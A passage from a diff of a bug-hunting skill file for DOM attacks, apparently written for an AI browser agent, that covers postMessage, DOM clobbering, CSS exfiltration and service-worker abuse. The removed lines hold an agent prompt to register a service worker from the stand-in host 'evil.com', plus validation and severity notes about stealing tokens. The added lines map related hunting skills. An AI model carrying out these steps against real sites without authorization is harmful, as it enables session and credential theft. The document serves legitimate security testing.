-# Check if malicious SW can be registered
-openswarm-browser \
-  "Task: Go to https://target.com. Open the browser console and try to register a service \
-   worker from 'https://evil.com/malicious-sw.js' with scope='/'. Report if registration \
-   succeeds or fails, and what error messages appear."
-```
-
-> **Note:** The headed browser runs on `DISPLAY=:0`. For headless execution, set `DISPLAY=:99` or use Xvfb.
-
----
-
-## Tools
-
-
-
-```bash
-# DOM Invader (Burp Suite) — automated DOM sink detection
-# postMessage-tracker (Chrome Extension)
-# CSS exfil toolkit: https://github.com/d0nut/mxss/css-exfil
-# pp-finder: https://github.com/nicowillis/pp-finder (prototype pollution grep)
-```
-
----
-
-## Validation
-
-- ✅ **DOM Clobbering:** HTML injection overwrites app variable, changes behavior
-- ✅ **PostMessage:** `event.data` contains session token or sensitive data from target
-- ✅ **CSS exfil:** HTTP request received for each correct token character
-- ✅ **SW abuse:** service worker registered, fetch events intercepted
-
-**Severity:**
-- PostMessage session theft: High/Critical
-- DOM Clobbering → XSS: High
-- CSS exfil of CSRF token → CSRF: Medium
-- Service Worker → persistent credential theft: Critical
-- CVSS 3.1: High (8.1 AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:N) — postMessage session theft
-- CVSS 3.1: High (7.1 AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:L/A:N) — DOM clobbering → XSS
-- CVSS 3.1: Critical (9.6 AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H) — service worker credential theft
+## Related Skills & Chains
+
+- **`hunt-xss`** — DOM XSS is the client-side half of the XSS class; the same payloads and bypass families (mXSS, clobbering, CSP bypass) apply, but Gate 0 here is browser execution, never curl reflection.
+- **`hunt-dom` vs `hunt-xss`** — hunt-dom owns source→sink mapping, postMessage, clobbering, and CSTI; hunt-xss owns server-side/reflected/stored XSS and CSP analysis. Cross-reference for chains (stored XSS in a renderer → clobbering gadget → token theft).
+- **`hunt-prototype-pollution`** — PP is a DOM-XSS enabler: polluting sanitizer config knobs (CVE-2024-45801) or Vue template options (#1106238) turns PP into client-side code execution.
+- **`hunt-service-worker`** — a service worker is a DOM-level man-in-the-middle; SW registration + token interception chains directly to session/ATO (#1439552/CVE-2022-1148).
+- **`hunt-ato`** — DOM XSS on auth/redirect pages or CSRF-token theft (#1422166) is an ATO primitive.
+- **`triage-validation`** — apply the browser Gate 0: no DOM finding without screenshot-backed execution + `mark_browser_verified`; curl reflection is rejected as proof.
 
 ---
 
